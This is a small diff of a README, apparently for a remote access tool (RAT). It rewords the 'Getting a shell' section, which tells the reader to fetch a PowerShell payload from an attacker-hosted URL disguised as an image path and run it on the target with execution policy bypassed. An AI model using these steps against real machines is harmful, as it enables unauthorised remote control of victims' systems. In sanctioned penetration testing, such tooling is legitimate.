@@ -30,13 +30,13 @@ You can have a proxy in front of your server that has a different URL.
 
 ### Getting a shell
 
-There are several way of executing the RAT on the target. One simple example is to use powershell:
+There are several ways to execute the RAT on the target. One example is to use PowerShell:
 
 ```
 http://192.168.1.5:8080/cat.png/ps/
 ```
 
-Once the file has been downloaded, execute it using the following command:
+Once the file has been downloaded, run the following command:
 
 ```
 powershell -exec bypass import-module .\file.ps1
